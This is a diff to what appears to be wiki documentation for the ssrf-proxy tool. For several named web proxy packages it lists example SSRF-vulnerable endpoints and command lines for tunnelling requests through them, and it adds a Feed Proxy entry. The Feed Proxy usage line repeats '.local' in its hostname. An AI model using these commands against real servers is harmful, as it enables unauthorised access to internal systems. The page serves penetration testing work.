@@ -8,7 +8,8 @@ This section contains SSRF Proxy usage patterns for known SSRF vulnerabilities.
 * [[cors-proxy|Vulnerable-Software#cors-proxy]]
 * [[corsproxy|Vulnerable-Software#corsproxy]]
 * [[GeoNode|Vulnerable-Software#geonode]]
-* [simplecart-js](Vulnerable Software#simplecart-js)
+* [[simplecart-js|Vulnerable Software#simplecart-js]]
+* [[Feed Proxy|Vulnerable Software#feed-proxy]]
 
 ***
 
@@ -25,13 +26,13 @@ This section contains SSRF Proxy usage patterns for known SSRF vulnerabilities.
 ```sh
 $ ssrf-proxy --guess-mime --guess-status
   --forward-cookies --body-to-uri --auth-to-uri
-  --rules base64,urlencode
+  --rules base64
   --url "http://poxy.local/poxy/index.php?q=xxURLxx&hl=1e9" 
 ```
 
 * `--guess-status` can be used as the proxy returns the response.
 * The default `--match` is sufficient as the response body contains only the HTTP response.
-* Specifying `hl=1e9` in the URL specifies the URL should be base64 encoded, so the `--rules base64,urlencode`  is required.
+* Specifying `hl=1e9` in the URL specifies the URL should be base64 encoded, so the `--rules base64` is required.
 * `--auth-to-uri` can be used as the proxy supports authentication in URLs.
 * `--forward-cookies` can be used as the proxy has a cookie jar.
 
@@ -50,14 +51,12 @@ $ ssrf-proxy --guess-mime --guess-status
 ```sh
 $ ssrf-proxy --guess-mime --guess-status
   --forward-method --forward-headers --forward-body
-  --rules urlencode
   --cookie "s=<COOKIE>"
   --url "http://glype.local/glype/browse.php?u=xxURLxx&f=norefer&b=4"
 ```
 
 * `--guess-status` can be used as the proxy returns the response.
 * `--forward-method`, `--forward-headers` and `--forward-body` can be used as the proxy accepts and forwards the request method, headers and body. Note that this will also forward the `s` cookie to the destination host.
-* `--rules urlencode` should be used as the xxURLxx placeholder exists within the query string.
 * The proxy makes use of anti-hotlinking functionality. A cookie is required to access the proxy and must be provided like so: `--cookie "s=<COOKIE>"`
 * `--forward-cookies` can be used as the proxy has a cookie jar.
 
@@ -76,7 +75,6 @@ $ ssrf-proxy --guess-mime --guess-status
 ```sh
 $ ssrf-proxy --guess-mime --guess-status
   --forward-method --forward-headers --forward-body
-  --rules urlencode
   --unescape
   --match 'contents":"(.*)"}\z'
   --url "http://php-simple-proxy.local/ba-simple-proxy.php?url=xxURLxx"
@@ -84,7 +82,6 @@ $ ssrf-proxy --guess-mime --guess-status
 
 * `--guess-status` can be used as the proxy returns the response.
 * `--forward-method`, `--forward-headers` and `--forward-body` can be used as the proxy accepts and forwards the request method, headers and body.
-* `--rules urlencode` should be used as the xxURLxx placeholder exists within the query string.
 * `--match 'contents":"(.*)"}\z'` should be used to extract the response from the JSON output.
 * `--unescape` should be used as the output is escaped.
 
@@ -103,7 +100,6 @@ $ ssrf-proxy --guess-mime --guess-status
 ```sh
 $ ssrf-proxy --guess-mime --guess-status
   --forward-method --forward-headers --forward-body
-  --rules urlencode
   --unescape
   --match 'contents":"(.*)"}\z'
   --url "http://php-json-proxy.local/JsonProxy.php?url=xxURLxx?.json"
@@ -111,7 +107,6 @@ $ ssrf-proxy --guess-mime --guess-status
 
 * `--guess-status` can be used as the proxy returns the response.
 * `--forward-method`, `--forward-headers` and `--forward-body` can be used as the proxy accepts and forwards the request method, headers and body.
-* `--rules urlencode` should be used as the xxURLxx placeholder exists within the query string.
 * `--match 'contents":"(.*)"}\z'` should be used to extract the response from the JSON output.
 * `--unescape` should be used as the output is escaped.
 
@@ -130,12 +125,14 @@ $ ssrf-proxy --guess-mime --guess-status
 ```sh
 $ ssrf-proxy --guess-mime --guess-status
   --forward-method --forward-headers --forward-body
+  --no-urlencode
   --match '\}\)\(\);</script>(.+)'
   --url "http://miniProxy.local/miniProxy/miniProxy.php/xxURLxx"
 ```
 
 * `--guess-status` can be used as the proxy returns the response.
 * `--forward-method`, `--forward-headers` and `--forward-body` can be used as the proxy accepts and forwards the request method, headers and body.
+* `--no-urlencode` must be used as miniProxy does not support URL encoded request URLs.
 * `--match '\}\)\(\);</script>(.+)'` should be used to extract the response.
 
 ***
@@ -152,15 +149,13 @@ $ ssrf-proxy --guess-mime --guess-status
 
 ```sh
 $ ssrf-proxy --guess-mime --guess-status
-  --body-to-uri --cookies-to-uri
-  --rules urlencode
+  --body-to-uri --cookies-to-uri --auth-to-uri
   --url "http://cors-proxy.local/cors-proxy/index.php?get=xxURLxx"
 ```
 
 * `--guess-status` can be used as the proxy returns the response.
 * `--auth-to-uri` can be used as the proxy supports authentication in URLs.
 * The default `--match` is sufficient as the response body contains only the HTTP response.
-* `--rules urlencode` should be used as the xxURLxx placeholder exists within the query string.
 
 ***
 
@@ -176,14 +171,16 @@ $ ssrf-proxy --guess-mime --guess-status
 
 ```sh
 $ ssrf-proxy --guess-mime --guess-status
-  --body-to-uri --cookies-to-uri
+  --body-to-uri --cookies-to-uri --auth-to-uri
   --rules noproto
+  --no-urlencode
   --url "http://corsproxy.local:1337/xxURLxx"
 ```
 
 * `--guess-status` can be used as the proxy returns the response.
 * `--auth-to-uri` can be used as the proxy supports authentication in URLs.
 * The default `--match` is sufficient as the response body contains only the HTTP response.
+* `--no-urlencode` must be used as corsproxy does not support URL encoded request URLs.
 * `--rules noproto` must be used as corsproxy does not accept a URL scheme in the destination URL.
 
 
@@ -202,14 +199,12 @@ $ ssrf-proxy --guess-mime --guess-status
 ```sh
 $ ssrf-proxy --guess-mime --guess-status
   --body-to-uri --cookies-to-uri
-  --rules urlencode
   --url 'http://geonode.local/proxy/?url=xxURLxx'
 ```
 
 * `--guess-status` can be used as the proxy returns the response.
 * The default `--match` is sufficient as the response body contains only the HTTP response.
 * `--auth-to-uri` cannot be used as the proxy does not support authentication in URLs.
-* `--rules urlencode` should be used as the xxURLxx placeholder exists within the query string.
 
 ***
 
@@ -219,18 +214,38 @@ $ ssrf-proxy --guess-mime --guess-status
 
 **Example SSRF**
 
-`http://simplecartjs.local/simplecart-js/test/inc/get-raw-javascript.php?file=xxURLxx`
+`http://simplecartjs.local/simplecart-js/test/inc/get-raw-javascript.php?file=http://example.com/`
 
 **Usage**
 
 ```sh
 $ ssrf-proxy --guess-mime --guess-status
-  --body-to-uri --cookies-to-uri
-  --rules urlencode
-  --url "http://simplecartjs.local/simplecart-js/test/inc/get-raw-javascript.php?file=http://example.com/"
+  --body-to-uri --cookies-to-uri --auth-to-uri
+  --url 'http://simplecartjs.local/simplecart-js/test/inc/get-raw-javascript.php?file=xxURLxx'
 ```
 
 * `--guess-status` can be used as the proxy returns the response.
 * The default `--match` is sufficient as the response body contains only the HTTP response.
 * `--auth-to-uri` can be used as the proxy supports authentication in URLs.
-* `--rules urlencode` should be used as the xxURLxx placeholder exists within the query string.
+
+***
+
+### Feed Proxy
+
+Feed Proxy is a PHP based proxy for retrieving remote RSS feeds. It comes bundled with software (such as ExtJS) and is vulnerable to file disclosure and SSRF.
+
+**Example SSRF**
+
+`http://feedproxy.local/extjs/examples/feed-viewer/feed-proxy.php?feed=xxURLxx`
+
+**Usage**
+
+```sh
+$ ssrf-proxy --guess-mime --guess-status
+  --body-to-uri --cookies-to-uri --auth-to-uri
+  --url 'http://feedproxy.local.local/extjs/examples/feed-viewer/feed-proxy.php?feed=http://example.com/'
+```
+
+* `--guess-status` can be used as the proxy returns the response.
+* `--auth-to-uri` can be used as the proxy supports authentication in URLs.
+* The default `--match` is sufficient as the response body contains only the HTTP response.
